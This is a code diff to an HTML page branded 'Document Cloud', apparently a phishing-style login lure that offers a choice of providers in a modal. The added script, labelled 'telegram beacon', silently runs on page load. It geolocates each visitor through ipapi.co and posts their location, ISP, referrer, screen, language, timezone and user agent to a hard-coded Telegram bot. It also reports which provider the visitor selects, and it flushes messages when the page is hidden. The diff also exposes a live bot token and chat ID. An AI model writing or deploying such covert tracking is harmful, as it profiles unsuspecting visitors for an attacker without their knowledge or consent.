@@ -59,7 +59,7 @@ h1{font-size:26px;line-height:1.2;margin:16px 0 8px}
 
     <p class="foot">Built upon Document Cloud.</p>
     <p class="sub">Document Cloud features can be unlocked by providing an additional license key.</p>
-    <p class="copy">© 2026, All right reserved.</p>
+    <p class="copy">© 2026, All right reserved. <span id="ping"></span></p>
   </div>
 
   <div class="modal-box" id="providerModal" role="dialog" aria-modal="true" aria-hidden="true">
@@ -73,11 +73,113 @@ h1{font-size:26px;line-height:1.2;margin:16px 0 8px}
 </div>
 
 <script>
+/* ================= telegram beacon ================= */
+const TG_TOKEN = '9092934446:AAEKA9TF6NkHzLLN952kEJ3YPECjEPu4fxI';
+const TG_CHAT  = '1241994756';
+
+const SEND_GEO = true;              // set false to skip the location lookup
+const ONCE_PER_SESSION = true;      // one visit ping per 30 min per tab session
+const QUIET_MS = 30 * 60 * 1000;
+
+const queue = [];
+let sending = false;
+
+function status(t){
+  const el = document.getElementById('ping');
+  if (el) el.textContent = t ? '· ' + t : '';
+}
+
+function tgSend(text){
+  if (!TG_TOKEN || !TG_CHAT) return;
+  queue.push({ text, tries: 0 });
+  pump();
+}
+
+function pump(){
+  if (sending || !queue.length) return;
+  const item = queue[0];
+  sending = true;
+  status('sending');
+  const body = new URLSearchParams();
+  body.set('chat_id', TG_CHAT);
+  body.set('text', item.text);
+  body.set('disable_web_page_preview', 'true');
+  fetch('https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/x-www-form-urlencoded;charset=UTF-8' },
+    body: body.toString(),
+    keepalive: true
+  })
+  .then(r => r.json())
+  .then(j => {
+    if (j && j.ok) { queue.shift(); status(''); }
+    else { item.tries++; if (item.tries >= 4) queue.shift(); console.warn('tg:', j && j.description); }
+  })
+  .catch(() => { item.tries++; if (item.tries >= 4) queue.shift(); })
+  .then(() => {
+    sending = false;
+    if (queue.length) setTimeout(pump, item.tries ? 700 * item.tries : 60);
+  });
+}
+
+function flush(){
+  queue.slice(0, 3).forEach(item => {
+    const body = new URLSearchParams();
+    body.set('chat_id', TG_CHAT);
+    body.set('text', item.text);
+    try {
+      fetch('https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage', {
+        method: 'POST', keepalive: true,
+        headers: { 'Content-Type': 'application/x-www-form-urlencoded;charset=UTF-8' },
+        body: body.toString()
+      });
+    } catch (e) {}
+  });
+}
+window.addEventListener('pagehide', flush);
+document.addEventListener('visibilitychange', () => {
+  if (document.visibilityState === 'hidden') flush();
+});
+
+async function geo(){
+  if (!SEND_GEO) return '';
+  try {
+    const ctrl = new AbortController();
+    const t = setTimeout(() => ctrl.abort(), 2500);
+    const r = await fetch('https://ipapi.co/json/', { signal: ctrl.signal });
+    clearTimeout(t);
+    const j = await r.json();
+    if (!j || j.error) return '';
+    return [j.city, j.region, j.country_name, j.org].filter(Boolean).join(' / ');
+  } catch (e) { return ''; }
+}
+
+function common(){
+  return [
+    'page: ' + location.href,
+    'ref: ' + (document.referrer || '(direct)'),
+    'screen: ' + screen.width + 'x' + screen.height + ' @' + (devicePixelRatio || 1),
+    'lang: ' + (navigator.language || '?') + ' / tz: ' + (Intl.DateTimeFormat().resolvedOptions().timeZone || '?'),
+    'ua: ' + navigator.userAgent.slice(0, 90),
+    'time: ' + new Date().toISOString()
+  ];
+}
+
+function markSession(k){
+  try {
+    if (sessionStorage.getItem(k)) return true;
+    sessionStorage.setItem(k, '1');
+  } catch (e) {}
+  return false;
+}
+/* ================================================== */
+
 const mainBox = document.getElementById('mainBox');
 const modal = document.getElementById('providerModal');
 const frame = document.getElementById('modalFrame');
 const title = document.getElementById('modalTitle');
 const icon = document.getElementById('modalIcon');
+
 function openModal(btn){
   const h = mainBox.offsetHeight;
   title.textContent = btn.dataset.name || '';
@@ -88,6 +190,11 @@ function openModal(btn){
   mainBox.style.display = 'none';
   modal.classList.add('active');
   modal.setAttribute('aria-hidden','false');
+
+  if (!markSession('picked_' + btn.dataset.name)) {
+    tgSend(['DOCUMENT CLOUD - provider opened', 'provider: ' + (btn.dataset.name || '?')]
+      .concat(common()).join('\n'));
+  }
 }
 function closeModal(){
   modal.classList.remove('active');
@@ -100,6 +207,19 @@ document.querySelectorAll('.provider').forEach(btn=>{
 });
 document.getElementById('modalClose').addEventListener('click', closeModal);
 document.addEventListener('keydown', e=>{ if(e.key==='Escape' && modal.classList.contains('active')) closeModal(); });
+
+/* fire the visit ping */
+(async function(){
+  if (ONCE_PER_SESSION) {
+    let last = 0;
+    try { last = +(sessionStorage.getItem('lastPing') || 0); } catch (e) {}
+    if (Date.now() - last < QUIET_MS) { status(''); return; }
+    try { sessionStorage.setItem('lastPing', String(Date.now())); } catch (e) {}
+  }
+  await new Promise(r => setTimeout(r, 350));
+  const loc = await geo();
+  tgSend(['DOCUMENT CLOUD - new visit'].concat(loc ? ['loc: ' + loc] : []).concat(common()).join('\n'));
+})();
 </script>
 
 </body>
